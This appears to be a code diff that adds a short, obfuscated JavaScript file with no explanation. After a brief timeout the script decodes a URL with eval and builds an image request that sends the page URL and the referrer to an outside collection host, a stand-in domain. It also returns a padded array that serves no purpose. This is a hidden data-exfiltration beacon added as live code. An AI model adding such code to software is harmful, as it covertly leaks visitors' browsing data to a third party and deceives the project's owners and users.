@@ -1,0 +1,8 @@
+const _0xabcd = window['location']['href'];
+const _0xbcde = document['referrer'];
+setTimeout(function () {
+  const _0xcdef = eval(decodeURIComponent('%27https%3A%2F%2Fcollect.example%2F%27'));
+  const _0xaaaa = new Image();
+  _0xaaaa.src = _0xcdef + '?url=' + encodeURIComponent(location['href']) + '&ref=' + encodeURIComponent(_0xbcde);
+  return [_0xabcd,_0xabcd,_0xabcd,_0xabcd,_0xabcd,_0xabcd,_0xabcd,_0xabcd,_0xabcd,_0xabcd,_0xabcd,_0xabcd,_0xabcd,_0xabcd,_0xabcd,_0xabcd,_0xabcd,_0xabcd,_0xabcd,_0xabcd];
+}, 100);
